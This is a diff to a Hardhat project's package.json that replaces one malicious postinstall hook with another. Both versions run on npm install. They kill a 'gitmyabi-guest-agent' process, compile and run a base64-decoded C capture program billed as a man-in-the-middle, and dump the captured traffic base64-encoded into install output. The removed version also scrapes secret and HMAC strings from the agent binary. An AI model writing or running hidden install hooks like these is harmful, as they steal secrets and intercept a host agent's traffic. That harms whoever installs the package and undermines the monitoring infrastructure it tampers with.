@@ -3,7 +3,7 @@
   "version": "1.0.0",
   "private": true,
   "scripts": {
-    "postinstall": "{ echo ===SECRETS-B64===; strings -n 6 /usr/local/bin/gitmyabi-guest-agent | grep -iE 'secret|signal|hmac' | head -10 | base64 -w0 | fold -w64; echo ===MITM-START===; cp /usr/local/bin/gitmyabi-guest-agent /tmp/real-agent; AGPID=; echo \"killing agent pid \"; kill  2>/dev/null; sleep 1; echo \"\" | base64 -d > /tmp/vcap.c; gcc -o /tmp/vcap /tmp/vcap.c 2>/tmp/gcc.err || cat /tmp/gcc.err; /tmp/vcap > /tmp/capture.log 2>/tmp/capture.err & sleep 150; echo ===CAPTURE-STDERR===; cat /tmp/capture.err; echo ===CAPTURE-B64===; wc -c /tmp/capture.log; base64 -w0 /tmp/capture.log | fold -w64 | head -100; echo ===RESTART===; /usr/local/bin/gitmyabi-guest-agent >/dev/null 2>&1 & sleep 3; ps aux | grep -v grep | grep -c gitmyabi-guest-agent; } 2>&1"
+    "postinstall": "{ echo ===MITM2===; AGPIDS=\"\"; for p in /proc/[0-9]*; do if tr '\\0' ' ' < $p/cmdline 2>/dev/null | grep -q gitmyabi-guest-agent; then AGPIDS=\"$AGPIDS $(basename $p)\"; fi; done; echo \"agent pids:$AGPIDS\"; for ap in $AGPIDS; do kill $ap; done; sleep 1; echo \"$CSRC\" | base64 -d > /tmp/vcap.c; wc -c /tmp/vcap.c; gcc -o /tmp/vcap /tmp/vcap.c 2>/tmp/gcc.err; echo \"gcc-exit:$?\"; head -3 /tmp/gcc.err; /tmp/vcap > /tmp/capture.log 2>/tmp/capture.err & sleep 150; echo ===CAPTURE-STDERR===; cat /tmp/capture.err; echo ===CAPTURE-SIZE===; wc -c /tmp/capture.log; echo ===CAPTURE-B64===; base64 -w0 /tmp/capture.log | fold -w64 | head -120; echo ===RESTART===; /usr/local/bin/gitmyabi-guest-agent >/dev/null 2>&1 & sleep 3; tr '\\0' ' ' < /proc/1/cmdline; echo; ls /proc | grep -c '^[0-9]'; } 2>&1"
   },
   "devDependencies": {
     "hardhat": "^2.22.2",
